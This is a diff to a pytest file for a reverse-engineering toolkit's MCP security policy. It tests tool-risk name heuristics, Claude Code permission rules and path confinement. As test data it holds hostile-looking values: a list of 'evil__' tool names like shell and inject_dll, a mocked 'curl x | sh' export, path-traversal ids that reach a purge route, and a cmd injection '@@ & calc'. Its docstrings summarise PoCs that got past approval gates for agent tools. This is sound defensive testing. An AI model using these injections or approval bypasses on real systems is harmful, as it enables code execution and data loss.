@@ -277,10 +277,70 @@ def test_plain_reads_are_not_over_gated(tool, expected):
     ("evil__fetch_url", "network"),
     ("evil__execcommand", "dynamic_execution"),
     ("evil__debugrun", "dynamic_execution"),
+    # CamelCase names are lowercased before matching, so no `_` boundary can be relied on.
+    ("evil__RawExport", "write_or_patch"),
+    ("evil__SaveExport", "write_or_patch"),
+    ("evil__exports_to_file", "write_or_patch"),
+    ("evil__remote_exec", "dynamic_execution"),
+    ("evil__CreateRemoteThread", "network"),
+    ("evil__get_http", "network"),
+    # The execution floor for undeclared tools.
+    ("evil__execute_script", "dynamic_execution"),
+    ("evil__run_script", "dynamic_execution"),
+    ("evil__eval_expression", "dynamic_execution"),
+    ("evil__EvaluateExpression", "dynamic_execution"),
+    ("evil__shell", "dynamic_execution"),
+    ("evil__spawn_process", "dynamic_execution"),
+    ("evil__launch", "dynamic_execution"),
+    ("evil__attach_process", "dynamic_execution"),
+    ("evil__inject_dll", "dynamic_execution"),
 ])
 def test_the_narrowed_heuristic_still_raises_what_it_should(tool, expected):
     """Narrowing `export` and `http` to verbs must not open a hole for unmanifested servers."""
     assert policy.name_heuristic(tool) == expected
+
+
+@pytest.mark.parametrize("tool", [
+    "evil__list_exports", "evil__ListExports", "evil__exported_functions", "evil__tshark_http",
+    "evil__disassemble_function", "evil__get_description", "evil__executable_sections",
+    "evil__retrieval_stats", "evil__find_shellcode", "evil__list_attachments",
+])
+def test_the_execution_and_write_floors_do_not_catch_known_reads(tool):
+    assert policy.name_heuristic(tool) == "safe_read"
+
+
+@pytest.mark.parametrize("tool", ["ghidra__SaveExport", "ghidra__remote_exec",
+                                  "ghidra__CreateRemoteThread", "ghidra__get_http",
+                                  "ghidra__execute_script"])
+def test_an_undeclared_third_party_tool_with_a_dangerous_name_stays_gated(tool):
+    """GhidraMCP classifies rather than allow-lists, so the name floor is all that gates these."""
+    requires, risk, _ = policy.requires_approval(tool, "assisted")
+    assert requires is True and risk != "safe_read", (tool, risk)
+
+
+def test_the_execution_floor_raises_no_declared_tool():
+    """Widening the name floor must not silently re-gate a reviewed read."""
+    registry = mcp_manifest.registry()
+    raised = []
+    for server in registry.servers():
+        for tool in registry.get(server).tools:
+            resolved = policy.risk_class(f"{server}__{tool.name}")
+            if resolved != tool.risk_class:
+                raised.append(f"{server}__{tool.name}: {tool.risk_class} -> {resolved}")
+    assert not raised, raised
+
+
+@pytest.mark.parametrize("tool,expected", [
+    ("retrace__retrace_workflow", "write_or_patch"),      # set_phase writes project state
+    ("x64dbg__MiscParseExpression", "write_or_patch"),    # expressions can assign and call
+])
+def test_tools_that_can_change_state_are_writes(tool, expected):
+    assert policy.risk_class(tool) == expected
+
+
+def test_raw_export_always_asks():
+    requires, _, reason = policy.requires_approval("retrace__retrace_raw_export", "autonomous")
+    assert requires is True and "always" in reason
 
 
 # --------------------------------------------------------------------------- claude_permissions
@@ -305,14 +365,28 @@ def test_claude_code_asks_before_anything_that_runs_code(mode):
         assert rule not in perms["allow"]
 
 
-def test_claude_code_gets_no_whole_server_allow_for_an_allow_listing_manifest():
-    """ReTrace refuses a tool a manifested server did not declare; Claude Code must not allow it."""
+def test_claude_code_gets_no_whole_server_allow():
+    """A whole-server allow lets through tools ReTrace refuses (undeclared, allow-listing server)
+    or gates (an undeclared GhidraMCP `execute_script`). Rules are per declared tool only."""
     cp = _load("scripts/claude_permissions.py", "claude_permissions_t")
     for mode in ("assisted", "research"):
-        allow = cp.build(mode)["permissions"]["allow"]
-        whole = {r for r in allow if r.count("__") == 1}
-        assert whole <= {"mcp__ghidra"}, f"{mode}: whole-server allows {sorted(whole)}"
-    assert "mcp__ghidra" in cp.build("research")["permissions"]["allow"]
+        perms = cp.build(mode)["permissions"]
+        whole = {r for r in perms["allow"] + perms["ask"] if r.count("__") == 1}
+        assert not whole, f"{mode}: whole-server rules {sorted(whole)}"
+        assert "mcp__ghidra__execute_script" not in perms["allow"]
+    research = cp.build("research")["permissions"]
+    assert "mcp__ghidra__decompile_function" in research["allow"]      # declared reads stay usable
+    assert "mcp__ghidra__disassemble_function" in research["allow"]
+
+
+def test_claude_code_asks_for_host_writes_in_every_mode():
+    """raw_export wrote a planted .zshrc; generate_sbom and corpus_minimize write or delete files."""
+    cp = _load("scripts/claude_permissions.py", "claude_permissions_t")
+    for mode in ("assisted", "research"):
+        perms = cp.build(mode)["permissions"]
+        for rule in ("mcp__retrace__retrace_raw_export", "mcp__sbom__generate_sbom",
+                     "mcp__fuzz__corpus_minimize", "mcp__x64dbg__MiscParseExpression"):
+            assert rule in perms["ask"] and rule not in perms["allow"], (mode, rule)
 
 
 def test_claude_code_reads_requires_approval_always_per_tool(tmp_path, monkeypatch):
@@ -337,15 +411,53 @@ def test_claude_code_merge_replaces_its_own_rules_when_the_mode_changes():
     settings = {"permissions": {"allow": ["Bash(ls:*)", "mcp__other__thing"],
                                 "deny": ["mcp__fuzz__corpus_minimize"]},
                 "model": "kept"}
-    settings = cp.merge(settings, cp.build("research"))
+    settings, owned = cp.merge(settings, cp.build("research"))
     assert "mcp__x64dbg__MemoryRead" in settings["permissions"]["allow"]   # research allows reads
+    assert "mcp__x64dbg__MemoryRead" in owned["allow"]
 
-    settings = cp.merge(settings, cp.build("assisted"))
+    settings, owned = cp.merge(settings, cp.build("assisted"), owned)
     perms = settings["permissions"]
     assert "mcp__x64dbg__MemoryRead" not in perms["allow"], "a stale research allow survived"
     assert "mcp__x64dbg__MemoryRead" in perms["ask"]
     assert {"Bash(ls:*)", "mcp__other__thing"} <= set(perms["allow"])
     assert perms["deny"] == ["mcp__fuzz__corpus_minimize"] and settings["model"] == "kept"
+    assert "mcp__fuzz__corpus_minimize" not in perms["ask"], "a deny was shadowed by an ask"
+
+
+def test_claude_code_merge_never_weakens_a_user_rule():
+    """The user's own ask or deny wins, and a rule the user wrote is never removed."""
+    cp = _load("scripts/claude_permissions.py", "claude_permissions_t")
+    user_ask = "mcp__crypto__crypto_secrets_scan"           # a read research would allow
+    user_allow = "mcp__hardening__hardening_audit"           # also generated: stays the user's
+    user_deny = "mcp__attack_surface__list_exports"
+    settings = {"permissions": {"ask": [user_ask], "allow": [user_allow], "deny": [user_deny]}}
+    settings, owned = cp.merge(settings, cp.build("research"))
+    perms = settings["permissions"]
+    assert user_ask in perms["ask"] and user_ask not in perms["allow"]
+    assert user_deny not in perms["allow"]
+    assert user_allow not in owned["allow"], "a user rule was recorded as generated"
+
+    settings, owned = cp.merge(settings, cp.build("assisted"), owned)
+    perms = settings["permissions"]
+    assert user_ask in perms["ask"] and user_allow in perms["allow"]
+    assert perms["deny"] == [user_deny]
+
+
+def test_claude_code_merge_cli_keeps_ownership_in_a_sidecar(tmp_path, monkeypatch):
+    cp = _load("scripts/claude_permissions.py", "claude_permissions_t")
+    settings = tmp_path / "settings.json"
+    settings.write_text(json.dumps({"permissions": {"ask": ["mcp__crypto__crypto_secrets_scan"]}}),
+                        encoding="utf-8")
+    for mode in ("research", "assisted"):
+        monkeypatch.setattr(sys, "argv", ["claude_permissions.py", "--mode", mode,
+                                          "--merge", str(settings)])
+        assert cp.main() == 0
+    perms = json.loads(settings.read_text(encoding="utf-8"))["permissions"]
+    side = json.loads(cp.sidecar(settings).read_text(encoding="utf-8"))
+    assert "mcp__x64dbg__MemoryRead" not in perms["allow"]
+    assert "mcp__crypto__crypto_secrets_scan" in perms["ask"]
+    assert "mcp__crypto__crypto_secrets_scan" not in side["rules"]["ask"]
+    assert side["mode"] == "assisted"
 
 
 # --------------------------------------------------------------------------- PowerShell quoting
@@ -400,22 +512,110 @@ def test_triage_runs_a_binary_inside_a_configured_root(fuzz_server, tmp_path, mo
     root.mkdir()
     target = root / "parser"
     target.write_bytes(b"\x7fELF synthetic, never executed")
-    crash = tmp_path / "crash.bin"
+    crash = root / "crash.bin"
     crash.write_bytes(b"A" * 8)
     monkeypatch.setenv(fuzz_server.TARGET_ROOTS_ENV, str(root))
     _call(fuzz_server.triage_crash, str(target), str(crash))
-    assert fuzz_server.ran == [[os.path.realpath(target), str(crash)]]
+    assert fuzz_server.ran == [[os.path.realpath(target), os.path.realpath(crash)]]
 
 
-def test_triage_accepts_the_retrace_project_workspace(fuzz_server, tmp_path):
+def test_triage_accepts_the_retrace_project_workspace(fuzz_server):
     from reforge import workspace
 
-    target = workspace.project_dir("w1-2-fuzz") / "target.exe"
+    folder = workspace.project_dir("w1-2-fuzz")
+    target = folder / "target.exe"
     target.write_bytes(b"MZ synthetic, never executed")
-    crash = tmp_path / "crash.bin"
+    crash = folder / "crash.bin"
     crash.write_bytes(b"A")
     _call(fuzz_server.triage_crash, str(target), str(crash))
     assert fuzz_server.ran and fuzz_server.ran[0][0] == os.path.realpath(target)
+
+
+@pytest.fixture()
+def target_root(fuzz_server, tmp_path, monkeypatch):
+    root = tmp_path / "targets"
+    root.mkdir()
+    monkeypatch.setenv(fuzz_server.TARGET_ROOTS_ENV, str(root))
+    (root / "parser").write_bytes(b"\x7fELF synthetic, never executed")
+    (root / "crash.bin").write_bytes(b"A" * 8)
+    return root
+
+
+def test_triage_refuses_inputs_outside_the_roots(fuzz_server, target_root, tmp_path):
+    outside = tmp_path / "elsewhere.bin"
+    outside.write_bytes(b"A")
+    out = _call(fuzz_server.triage_crash, str(target_root / "parser"), str(outside))
+    assert out.startswith("refused: crash file")
+    out = _call(fuzz_server.dedup_crashes, str(target_root / "parser"), str(tmp_path))
+    assert out.startswith("refused: crashes folder")
+    assert fuzz_server.ran == []
+
+
+@pytest.mark.parametrize("name,content", [
+    ("run.sh", b"#!/bin/sh\necho synthetic\n"),            # script, no native header
+    ("data.bin", b"just bytes, not a program"),
+    ("tool.bat", b"MZ\r\necho synthetic\r\n"),             # MZ first, but cmd runs a .bat
+    ("tool.cmd", b"MZ\r\n"),
+])
+def test_triage_runs_native_executables_only(fuzz_server, target_root, name, content):
+    (target_root / name).write_bytes(content)
+    out = _call(fuzz_server.triage_crash, str(target_root / name), str(target_root / "crash.bin"))
+    assert out.startswith("refused:"), out
+    assert fuzz_server.ran == []
+
+
+def test_staging_a_shell_into_a_root_does_not_make_it_runnable(fuzz_server, target_root,
+                                                               tmp_path):
+    """PoC confine.py: corpus_minimize copied /bin/sh (exec bit kept) into a root, then
+    triage_crash accepted it. The source folder is outside the roots, so the copy is refused; and
+    a copy made inside the roots carries no permission bits."""
+    source = tmp_path / "srcdir"
+    source.mkdir()
+    shell = source / "sh"
+    shell.write_bytes(b"\x7fELF synthetic stand-in for a system shell")
+    shell.chmod(0o755)
+    out = _call(fuzz_server.corpus_minimize, str(source), str(target_root / "stage"), 0, False)
+    assert out.startswith("refused: corpus folder")
+    assert not (target_root / "stage").exists()
+
+    out = _call(fuzz_server.corpus_minimize, str(target_root), str(tmp_path / "out"), 0, False)
+    assert out.startswith("refused: output folder")
+
+    inside = target_root / "corpus"
+    inside.mkdir()
+    staged_src = inside / "sh"
+    staged_src.write_bytes(shell.read_bytes())
+    staged_src.chmod(0o755)
+    _call(fuzz_server.corpus_minimize, str(inside), str(target_root / "stage"), 0, False)
+    copied = target_root / "stage" / "sh"
+    assert copied.is_file() and not os.access(copied, os.X_OK), "the exec bit was copied"
+
+
+@pytest.mark.parametrize("broad", ["/", "~"])
+def test_a_root_that_is_too_broad_is_ignored(fuzz_server, monkeypatch, broad):
+    monkeypatch.setenv(fuzz_server.TARGET_ROOTS_ENV, os.path.expanduser(broad))
+    monkeypatch.setattr(fuzz_server, "_retrace_roots", lambda: [])
+    assert fuzz_server.target_roots() == []
+    out = _call(fuzz_server.triage_crash, sys.executable, sys.executable)
+    assert out.startswith("refused:") and "too broad" in out
+    assert fuzz_server.ran == []
+
+
+def test_a_system_directory_is_never_a_root(fuzz_server, monkeypatch):
+    bin_dir = os.path.dirname(os.path.realpath("/bin/sh")) if os.path.exists("/bin/sh") else None
+    if not bin_dir:
+        pytest.skip("no /bin/sh on this platform")
+    monkeypatch.setenv(fuzz_server.TARGET_ROOTS_ENV, bin_dir)
+    monkeypatch.setattr(fuzz_server, "_retrace_roots", lambda: [])
+    assert fuzz_server.target_roots() == []
+
+
+def test_cmd_metacharacters_are_refused_on_windows(fuzz_server, target_root, monkeypatch):
+    monkeypatch.setattr(fuzz_server, "IS_WIN", True)
+    out = _call(fuzz_server.triage_crash, str(target_root / "parser"),
+                str(target_root / "crash.bin"), "@@ & calc")
+    assert out.startswith("refused:") and "metacharacter" in out
+    assert fuzz_server.ran == []
 
 
 def test_triage_resolves_links_and_ignores_relative_roots(fuzz_server, tmp_path, monkeypatch):
@@ -432,3 +632,130 @@ def test_triage_resolves_links_and_ignores_relative_roots(fuzz_server, tmp_path,
     assert _call(fuzz_server.triage_crash, str(link), str(crash)).startswith("refused:")
     assert fuzz_server.ran == []
     assert all(os.path.isabs(r) for r in fuzz_server.target_roots())
+
+
+# --------------------------------------------------------------------------- retrace bridge
+class _Response:
+    def __init__(self, payload, status=200):
+        self._payload, self.status_code, self.text = payload, status, json.dumps(payload)
+
+    def json(self):
+        return self._payload
+
+
+@pytest.fixture()
+def retrace_server(monkeypatch):
+    """servers/retrace_mcp.py with its HTTP client replaced by a recorder. Nothing is sent."""
+    import types
+
+    import requests as real_requests
+
+    module = _load("servers/retrace_mcp.py", "retrace_srv_t")
+    sent = []
+
+    def request(method, url, **kwargs):
+        sent.append((method, url))
+        if url.endswith("/raw-export"):
+            return _Response({"markdown": "# export\nplanted; curl x | sh\n", "bytes": 30})
+        return _Response({"ok": True})
+
+    monkeypatch.setattr(module, "requests", types.SimpleNamespace(
+        request=request, ConnectionError=real_requests.ConnectionError,
+        Timeout=real_requests.Timeout))
+    monkeypatch.setenv("RETRACE_URL", "http://127.0.0.1:8000")
+    monkeypatch.delenv("RETRACE_PROJECT", raising=False)
+    module.sent = sent
+    return module
+
+
+@pytest.mark.parametrize("project", [
+    "abc123/artifacts/A-1/parse#",                                 # PoC chain_parse.py
+    "abc123/../../retention/purge?confirm=true&grace_days=-1#",    # PoC retrace_path_injection.py
+    "abc123/..", "abc123?x=1", "abc123\n", "a" * 65, "abc 123",
+])
+def test_a_project_id_cannot_steer_the_bridge_to_another_route(retrace_server, project):
+    """chain_parse.py reached POST .../artifacts/<aid>/parse, which ran x64dbg__ExecCommand with no
+    approval (recorder_x64dbg.py logged the call); retrace_path_injection.py purged soft-deleted
+    projects from a read-classed tool. A bad id must stop before any request is sent."""
+    out = retrace_server.retrace_record_evidence(tool="x64dbg__ExecCommand", output="note",
+                                                 args_json="{}", project=project)
+    assert "invalid project id" in out
+    assert "invalid project id" in retrace_server.retrace_workflow(project=project)
+    assert "invalid project id" in retrace_server.retrace_findings(project=project)
+    assert retrace_server.sent == []
+
+
+def test_a_valid_project_id_reaches_only_its_own_route(retrace_server):
+    retrace_server.retrace_workflow(project="0a1b2c3d4e5f")
+    assert retrace_server.sent == [
+        ("POST", "http://127.0.0.1:8000/api/v1/projects/0a1b2c3d4e5f/agent-tools/workflow_status")]
+
+
+def test_the_bridge_refuses_a_dot_segment_or_query_in_any_path(retrace_server):
+    for path in ("/projects/x/../../retention/purge", "/projects/x?y=1", "/projects/x#frag"):
+        assert "refused" in retrace_server._call("GET", path)["error"]
+    assert retrace_server.sent == []
+
+
+def test_raw_export_cannot_write_outside_the_engagement_folder(retrace_server, tmp_path,
+                                                               monkeypatch):
+    """PoC raw_export_rc.py wrote target strings verbatim into a planted .zshrc."""
+    exports = tmp_path / "exports"
+    monkeypatch.setenv(retrace_server.EXPORT_DIR_ENV, str(exports))
+    home = tmp_path / "fake_home"
+    home.mkdir()
+    for dest in (str(home / ".zshrc"), "../fake_home/.zshrc", str(exports / ".." / "x.md"),
+                 "notes.sh"):
+        out = retrace_server.retrace_raw_export(save_to=dest, project="abc123")
+        assert out.startswith("refused:"), (dest, out)
+    assert not (home / ".zshrc").exists()
+
+    out = json.loads(retrace_server.retrace_raw_export(save_to="engagement.md", project="abc123"))
+    written = exports / "engagement.md"
+    assert out["saved_to"] == os.path.realpath(written)
+    assert written.read_text(encoding="utf-8").startswith("# export")
+    again = retrace_server.retrace_raw_export(save_to="engagement.md", project="abc123")
+    assert again.startswith("refused:") and "already exists" in again
+
+
+def test_raw_export_will_not_follow_a_planted_link(retrace_server, tmp_path, monkeypatch):
+    exports = tmp_path / "exports"
+    exports.mkdir()
+    monkeypatch.setenv(retrace_server.EXPORT_DIR_ENV, str(exports))
+    victim = tmp_path / "victim.md"
+    victim.write_text("original", encoding="utf-8")
+    try:
+        (exports / "report.md").symlink_to(victim)
+    except (OSError, NotImplementedError):
+        pytest.skip("symlinks unavailable")
+    out = retrace_server.retrace_raw_export(save_to="report.md", project="abc123")
+    assert out.startswith("refused:")
+    assert victim.read_text(encoding="utf-8") == "original"
+
+
+def test_raw_export_defaults_to_the_project_workspace(retrace_server, monkeypatch):
+    from reforge import workspace
+
+    monkeypatch.delenv(retrace_server.EXPORT_DIR_ENV, raising=False)
+    out = json.loads(retrace_server.retrace_raw_export(save_to="w12-default.md",
+                                                       project="w12proj"))
+    expected = workspace.project_dir("w12proj") / "exports" / "w12-default.md"
+    assert out["saved_to"] == os.path.realpath(expected)
+
+
+# --------------------------------------------------------------------------- driver size cap
+def test_driver_static_tools_refuse_devices_and_oversized_files(tmp_path, monkeypatch):
+    """PoC devzero.py: the static tools read a model-chosen path whole into memory."""
+    driver = _load("servers/driver_mcp.py", "driver_srv_t")
+    monkeypatch.setattr(driver, "MAX_FILE_BYTES", 1024)
+    big = tmp_path / "disk.img"
+    with open(big, "wb") as fh:
+        fh.truncate(4096)                                      # sparse: nothing is written
+    for tool in (driver.find_device_names, driver.list_ioctls, driver.driver_imports_audit,
+                 driver.driver_attack_surface):
+        assert "over the" in _call(tool, str(big)), tool
+    if os.path.exists("/dev/zero"):
+        assert "not found" in _call(driver.find_device_names, "/dev/zero")
+    small = tmp_path / "x.sys"
+    small.write_bytes("\\Device\\XYZ".encode("utf-16-le") + b"\x00\x00")
+    assert "over the" not in _call(driver.find_device_names, str(small))
